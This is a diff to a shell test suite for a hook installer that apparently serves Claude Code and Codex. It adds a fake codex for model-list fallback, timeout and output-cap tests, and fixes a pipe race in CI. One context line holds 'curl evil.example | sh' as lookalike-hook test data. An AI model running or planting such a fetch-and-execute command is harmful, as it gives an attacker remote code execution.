@@ -444,9 +444,65 @@ rm -rf "$T/.cursor" "$T/override" "$T/plain" "${LK:?}"
 echo "== ownership rule: lookalikes are neither trusted nor stripped"
 # A stand-in app-server: hooks/list reads hooks.json, config/batchWrite records what was trusted.
 cat > "$T/fake-codex.py" <<'PY'
-import json, os, sys
+import json, os, sys, time
 home, log = os.environ["CODEX_HOME"], os.environ["FAKE_LOG"]
 open(os.environ["FAKE_ENV"], "w").write("\n".join(sorted(os.environ)) + "\n")
+open(os.environ["FAKE_CALLS"], "a").write(" ".join(sys.argv[1:]) + "\n")
+
+def mode(var):
+    try:
+        return open(os.environ[var]).read().strip()
+    except OSError:
+        return "ok"
+
+CAP = 2 * 1024 * 1024
+def bundled(size):
+    # The real shape of `codex debug models --bundled` (codex-cli 0.174.0): {models: [...]}, each entry
+    # carrying its full base_instructions, which is why the output is ~920 KB. File order is not
+    # priority order, and two entries are hidden.
+    def levels(*efforts):
+        return [{"effort": e, "description": "d"} for e in efforts]
+    def model(slug, name, visibility, priority, efforts, extra=""):
+        return {"slug": slug, "display_name": name, "description": "d", "default_reasoning_level": "low",
+                "supported_reasoning_levels": levels(*efforts), "shell_type": "unified_exec",
+                "visibility": visibility, "supported_in_api": True, "priority": priority,
+                "base_instructions": extra}
+    full = ["low", "medium", "high", "xhigh", "max", "ultra"]
+    doc = {"models": [
+        model("gpt-6.1-terra", "GPT-6.1 Terra", "list", 3, full[:5]),
+        model("gpt-daybreak-blue-latest", "Daybreak Blue", "hide", 11, full),
+        model("gpt-5.5", "GPT-5.5", "list", 13, full[:4]),
+        model("gpt-6.2-sol", "GPT-6.2-Sol", "list", 1, full),
+        model("codex-auto-review", "Codex Auto Review", "hide", 43, full[:5]),
+        model("gpt-6.2-astra", "GPT-6.2-Astra", "list", 2, full),
+    ]}
+    doc["models"][3]["base_instructions"] = "x" * (size - len(json.dumps(doc, separators=(",", ":"))))
+    return json.dumps(doc, separators=(",", ":"))
+
+if sys.argv[1:] == ["debug", "models", "--bundled"]:
+    open(os.environ["FAKE_PID"], "w").write(str(os.getpid()))
+    m = mode("FAKE_MODELS_MODE")
+    if m == "ok":
+        sys.stdout.write(bundled(920000))
+    elif m == "cap":          # exactly the cap: still accepted
+        sys.stdout.write(bundled(CAP))
+    elif m == "over":         # one byte past the cap, then stays alive: only a kill ends it
+        sys.stdout.write(bundled(CAP + 1)); sys.stdout.flush(); time.sleep(300)
+    elif m == "fail":         # a complete catalog, then a failing exit: the status wins
+        sys.stdout.write(bundled(2000)); sys.stdout.flush(); sys.exit(3)
+    elif m == "junk":
+        sys.stdout.write('{"models": [{"slug": "gpt-6.2-sol", ')
+    elif m == "nomodels":
+        sys.stdout.write('{"data": []}')
+    elif m == "nonelisted":
+        sys.stdout.write('{"models": [{"slug": "a", "display_name": "A", "visibility": "hide", "priority": 1}]}')
+    elif m == "hang":
+        sys.stdout.flush(); time.sleep(300)
+    sys.stdout.flush()
+    sys.exit(0)
+if sys.argv[1:] != ["app-server"]:
+    sys.stderr.write("fake codex: unexpected arguments %r\n" % sys.argv[1:]); sys.exit(2)
+
 state = os.path.join(home, "fake-trusted.json")
 trusted = json.load(open(state)) if os.path.exists(state) else {}
 cmds = {}
@@ -455,7 +511,40 @@ for line in sys.stdin:
     if "id" not in msg:
         continue
     method, res = msg["method"], {}
-    if method == "hooks/list":
+    if method == "model/list":
+        m = mode("FAKE_APP_MODE")
+        p = msg["params"]
+        open(os.environ["FAKE_MODELLIST"], "a").write(json.dumps(p, sort_keys=True) + "\n")
+        if m == "hang":
+            open(os.environ["FAKE_APPPID"], "w").write(str(os.getpid()))
+            time.sleep(300)
+        if m == "exit":
+            sys.exit(0)
+        if m == "flood":
+            # More than the reply cap in one unfinished line, then silence: the helper must stop it at the cap.
+            open(os.environ["FAKE_APPPID"], "w").write(str(os.getpid()))
+            for _ in range(48):
+                sys.stdout.write("x" * 65536)
+                sys.stdout.flush()
+            time.sleep(300)
+        if m == "error":
+            print(json.dumps({"id": msg["id"], "error": {"code": -32603, "message": "not signed in"}}), flush=True)
+            continue
+        assert p["limit"] == 100 and p["includeHidden"] is False, p
+        def entry(model, name, default, efforts, hidden=False):
+            return {"id": model, "model": model, "displayName": name, "description": "d", "hidden": hidden,
+                    "isDefault": default, "defaultReasoningEffort": "medium",
+                    "supportedReasoningEfforts": [{"reasoningEffort": e, "description": "d"} for e in efforts]}
+        if m == "empty":
+            res = {"data": [], "nextCursor": None}
+        elif p.get("cursor") is None:
+            res = {"data": [entry("acct-pro", "Acct Pro", True, ["low", "medium", "high"]),
+                            entry("acct-secret", "Hidden", False, ["low"], hidden=True)],
+                   "nextCursor": "page2"}
+        else:
+            assert p["cursor"] == "page2", p
+            res = {"data": [entry("acct-mini", "Acct Mini", False, ["low", "medium"])], "nextCursor": None}
+    elif method == "hooks/list":
         out = []
         doc = json.load(open(os.path.join(home, "hooks.json")))
         for ev, groups in doc.get("hooks", {}).items():
@@ -484,7 +573,7 @@ for line in sys.stdin:
 PY
 # The log paths are baked in: codex app-server is spawned with an allowlisted environment, so a
 # FAKE_LOG (or FAKE_FORGET) exported by the test would never reach it.
-printf '#!/bin/sh\nFAKE_LOG="%s" FAKE_ENV="%s" FAKE_FORGET="%s" exec python3 -I "%s" "$@"\n' "$T/trust.log" "$T/fake-env.txt" "$T/forget.log" "$T/fake-codex.py" > "$T/fake-codex"; chmod +x "$T/fake-codex"
+printf '#!/bin/sh\nFAKE_LOG="%s" FAKE_ENV="%s" FAKE_FORGET="%s" FAKE_CALLS="%s" FAKE_PID="%s" FAKE_APPPID="%s" FAKE_MODELLIST="%s" FAKE_MODELS_MODE="%s" FAKE_APP_MODE="%s" exec python3 -I "%s" "$@"\n' "$T/trust.log" "$T/fake-env.txt" "$T/forget.log" "$T/fake-calls.log" "$T/fake-pid" "$T/fake-app-pid" "$T/modellist.log" "$T/models-mode" "$T/app-mode" "$T/fake-codex.py" > "$T/fake-codex"; chmod +x "$T/fake-codex"
 TLOG="$T/trust.log"; : > "$TLOG"
 cat > "$T/cmds.py" <<'PY'
 import json, sys
@@ -602,6 +691,107 @@ import json
 c=[x['command'] for g in json.load(open('$SETTINGS'))['hooks']['Stop'] for x in g['hooks']]
 assert c==['echo bellhop-hook','curl evil.example | sh # bellhop-hook',\"'/old/place/bellhop-hook' --evil\"], c"
 rm -rf "${CX:?}" "${CLAUDE:?}"
+
+echo "== codex-models: the account's list, the bundled fallback, and every way they fail"
+# The fake codex answers `app-server` (model/list) and `debug models --bundled`, and exits 2 on any
+# other arguments. $T/app-mode and $T/models-mode pick what each answers; the log paths are baked
+# into the wrapper because the child gets only an allowlisted environment.
+FC="$T/fake-codex"; MH="$T/models-home"; mkdir -p "$MH"
+setmode() { printf '%s' "$2" > "$T/$1-mode"; }
+# A 40 s guard turns a hung helper into rc 999 instead of a hung script; a healthy run is far inside it.
+runmodels() {
+  rm -f "$T/fake-calls.log" "$T/modellist.log" "$T/fake-pid" "$T/fake-app-pid" "$T/m.out" "$T/m.err"
+  CODEX_HOME="$MH" BELLHOP_CODEX="${1-$FC}" "$HOOK" codex-models >"$T/m.out" 2>"$T/m.err" & local mp=$!
+  for _ in $(seq 400); do kill -0 "$mp" 2>/dev/null || break; sleep 0.1; done
+  if kill -0 "$mp" 2>/dev/null; then kill -9 "$mp"; wait "$mp" 2>/dev/null; rc=999; else wait "$mp"; rc=$?; fi
+}
+mjq() { python3 -I -c "import json;d=json.load(open('$T/m.out'));assert $1"; }
+dead() { test -s "$1" && ! kill -0 "$(cat "$1")" 2>/dev/null; }
+BUNDLED_SOL='{"id":"gpt-6.2-sol","name":"GPT-6.2-Sol","efforts":["low","medium","high","xhigh","max","ultra"]}'
+BUNDLED_ASTRA='{"id":"gpt-6.2-astra","name":"GPT-6.2-Astra","efforts":["low","medium","high","xhigh","max","ultra"]}'
+BUNDLED_TERRA='{"id":"gpt-6.1-terra","name":"GPT-6.1 Terra","efforts":["low","medium","high","xhigh","max"]}'
+BUNDLED_55='{"id":"gpt-5.5","name":"GPT-5.5","efforts":["low","medium","high","xhigh"]}'
+BUNDLED_ALL="{\"v\":1,\"source\":\"bundled\",\"models\":[$BUNDLED_SOL,$BUNDLED_ASTRA,$BUNDLED_TERRA,$BUNDLED_55]}"
+
+# The account's list (model/list on the app-server) is the first source.
+setmode app ok; setmode models fail
+export BELLHOP_TEST_SECRET_TOKEN=x
+runmodels
+unset BELLHOP_TEST_SECRET_TOKEN
+check "models/account: exit 0" test $rc -eq 0
+check "models/account: stdout is one line" test "$(wc -l < "$T/m.out" | tr -d ' ')" = "1"
+check "models/account: exact JSON, source account, both pages, hidden dropped, isDefault only on the default" mjq "d == {'v':1,'source':'account','models':[
+  {'id':'acct-pro','name':'Acct Pro','efforts':['low','medium','high'],'isDefault':True},
+  {'id':'acct-mini','name':'Acct Mini','efforts':['low','medium']}]}"
+check "models/account: model/list asked with limit 100, no hidden, then the cursor" test "$(cat "$T/modellist.log")" = '{"includeHidden": false, "limit": 100}
+{"cursor": "page2", "includeHidden": false, "limit": 100}'
+check "models/account: the bundled catalog was not run" test "$(cat "$T/fake-calls.log")" = "app-server"
+check "models/account: the child saw an allowlisted environment (secret dropped, CODEX_HOME passed)" bash -c "
+  [ -s '$T/fake-env.txt' ] && ! grep -qx BELLHOP_TEST_SECRET_TOKEN '$T/fake-env.txt' && grep -qx CODEX_HOME '$T/fake-env.txt'"
+check "models/account: nothing was written to the Codex home" test -z "$(ls -A "$MH")"
+
+# Every way the app-server can fail falls back to the bundled catalog.
+setmode models ok
+check "models/bundled: the fixture is larger than a pipe buffer (about 920 KB)" test "$(CODEX_HOME="$MH" "$FC" debug models --bundled | wc -c | tr -d ' ')" = "920000"
+setmode app error
+runmodels
+check "models/fallback: app-server error: exit 0" test $rc -eq 0
+check "models/fallback: app-server error: the bundled list, hidden dropped, ordered by priority, source bundled" mjq "d == json.loads('''$BUNDLED_ALL''')"
+check "models/fallback: app-server error: no isDefault on bundled entries" bash -c "! grep -q isDefault '$T/m.out'"
+check "models/fallback: the app-server was asked first, then the bundled catalog, nothing else" test "$(cat "$T/fake-calls.log")" = "app-server
+debug models --bundled"
+setmode app exit
+runmodels
+check "models/fallback: app-server dies mid-call: bundled list" mjq "d['source'] == 'bundled' and len(d['models']) == 4"
+setmode app empty
+runmodels
+check "models/fallback: app-server lists no models: bundled list" mjq "d['source'] == 'bundled' and len(d['models']) == 4"
+setmode app hang
+runmodels
+check "models/fallback: app-server never answers: bundled list after its limit" mjq "d['source'] == 'bundled' and len(d['models']) == 4"
+check "models/fallback: the silent app-server was killed" dead "$T/fake-app-pid"
+setmode app flood
+runmodels
+check "models/fallback: app-server floods stdout: bundled list" mjq "d['source'] == 'bundled' and len(d['models']) == 4"
+check "models/fallback: the flood is stopped at the cap, not left to the time limit" grep -q 'reply is over 2097152 bytes' "$T/m.err"
+check "models/fallback: the flooding app-server was killed" dead "$T/fake-app-pid"
+
+# The bundled catalog's own limits and failures (the app-server fails every time here).
+setmode app error
+setmode models cap
+runmodels
+check "models/bundled: output of exactly 2 MB is read whole" mjq "d['source'] == 'bundled' and len(d['models']) == 4"
+setmode models over
+runmodels
+check "models/bundled: output one byte over 2 MB: exit 4" test $rc -eq 4
+check "models/bundled: over the cap: nothing on stdout" test ! -s "$T/m.out"
+check "models/bundled: over the cap is named as the reason, not a timeout" grep -q 'output is over 2097152 bytes' "$T/m.err"
+check "models/bundled: over the cap: the child was killed" dead "$T/fake-pid"
+setmode models fail
+runmodels
+check "models/bundled: non-zero exit with a whole catalog: exit 4" test $rc -eq 4
+check "models/bundled: non-zero exit: nothing on stdout" test ! -s "$T/m.out"
+check "models/bundled: non-zero exit is named as the reason" grep -q 'exited with status 3' "$T/m.err"
+for bad in junk nomodels nonelisted; do
+  setmode models $bad
+  runmodels
+  check "models/bundled: $bad output: exit 4 and nothing on stdout" bash -c "[ $rc -eq 4 ] && [ ! -s '$T/m.out' ]"
+done
+setmode models hang
+runmodels
+check "models/bundled: a child that never answers is stopped at the limit: exit 4" test $rc -eq 4
+check "models/bundled: the limit is named as the reason" grep -q 'did not finish within 5 seconds' "$T/m.err"
+check "models/bundled: nothing on stdout after the limit" test ! -s "$T/m.out"
+check "models/bundled: the silent child was killed" dead "$T/fake-pid"
+
+# No codex at all, and the rules that hold for every path.
+setmode models ok; setmode app ok
+runmodels ""
+check "models/missing: no codex found: exit 4" test $rc -eq 4
+check "models/missing: nothing on stdout" test ! -s "$T/m.out"
+check "models/missing: says codex was not found" grep -q 'codex not found' "$T/m.err"
+check "models/rules: no file under Sources names auth.json" bash -c "! grep -rq 'auth\\.json' Sources"
+rm -f "$T/app-mode" "$T/models-mode"
 
 echo "== await: the phone-approval waiter against a fake app on decide.sock"
 DSOCK="$SUPPORT/decide.sock"
@@ -1382,24 +1572,42 @@ sl="$(awk -F'\t' '$1=="statusLine"{print $2}' "$T/lc-claude.tsv")"
 out="$(printf '{"rate_limits":{"five_hour":{"used_percentage":12,"resets_at":1}}}' | sh -c "$sl" 2>&1)"; rc=$?
 check "program present: the status line command reads the usage on stdin and prints it" test $rc -eq 0 -a "$out" = "5h 12% used"
 
+# Runs `shell -c cmd` with the payload `producer...` prints on its stdin, merging stderr into stdout,
+# and returns the command's own exit status. A pipeline would also return the producer's status, and
+# a command that exits without reading stdin (every one here, once the program is gone) can close the
+# pipe before the producer writes: the producer then dies with SIGPIPE (141), or, when the runner
+# started the job with SIGPIPE ignored, printf fails with EPIPE (1). Which one lost the race varied
+# per run and per command, so CI failed on a single command now and then. A process substitution's
+# status never reaches this function's caller.
+feed_cmd() { local shell="$1" cmd="$2"; shift 2; "$shell" -c "$cmd" 2>&1 < <("$@" 2>/dev/null); }
+# The producer is deliberately slow, so the command has already exited and closed its stdin when the
+# payload is written: the case the old pipeline lost at random. SIGPIPE ignored is how some runners start jobs.
+race_producer() { sleep 0.3; printf '{"hook_event_name":"Stop"}'; }
+out="$(trap '' PIPE; feed_cmd bash true race_producer)"; rc=$?
+check "feed_cmd: a command that never reads stdin exits 0 even when the payload is written after it exited" test $rc -eq 0 -a -z "$out"
+out="$(trap '' PIPE; feed_cmd bash 'exit 3' race_producer)"; rc=$?
+check "feed_cmd: still returns the command's own non-zero status" test $rc -eq 3
+(trap '' PIPE; race_producer 2>/dev/null | bash -c true; exit "${PIPESTATUS[0]}") >/dev/null 2>&1; rc=$?
+check "feed_cmd: the plain pipeline it replaces does fail that way (the race is real)" test $rc -ne 0
+
 # The program is gone (brew uninstall). Every command is now a no-op: exit 0, no output, any shell.
 rm -f "$AH"
 for shell in sh bash zsh; do
   bad_runs=0
   for tsv in claude codex; do
     while IFS=$'\t' read -r ev cmd; do
-      out="$(printf '{"session_id":"gone","hook_event_name":"%s"}' "$ev" | "$shell" -c "$cmd" 2>&1)"; rc=$?
+      out="$(feed_cmd "$shell" "$cmd" printf '{"session_id":"gone","hook_event_name":"%s"}' "$ev")"; rc=$?
       [ $rc -eq 0 ] && [ -z "$out" ] || { bad_runs=$((bad_runs+1)); echo "    $shell $ev: rc=$rc out=$out"; }
     done < "$T/lc-$tsv.tsv"
   done
   check "program gone ($shell): all 26 commands exit 0 with no output" test $bad_runs -eq 0
 done
 while IFS=$'\t' read -r ev cmd; do
-  out="$(printf '{"session_id":"gone","hook_event_name":"%s"}' "$ev" | sh -c "$cmd" 2>&1)"; rc=$?
+  out="$(feed_cmd sh "$cmd" printf '{"session_id":"gone","hook_event_name":"%s"}' "$ev")"; rc=$?
   check "program gone: Claude $ev command exits 0, no output" test $rc -eq 0 -a -z "$out"
 done < "$T/lc-claude.tsv"
 while IFS=$'\t' read -r ev cmd; do
-  out="$(printf '{"session_id":"gone","hook_event_name":"%s"}' "$ev" | sh -c "$cmd" 2>&1)"; rc=$?
+  out="$(feed_cmd sh "$cmd" printf '{"session_id":"gone","hook_event_name":"%s"}' "$ev")"; rc=$?
   check "program gone: Codex $ev command exits 0, no output" test $rc -eq 0 -a -z "$out"
 done < "$T/lc-codex.tsv"
 check "program gone: no files were created by the hooks" test ! -e "$SPOOL/gone.json"
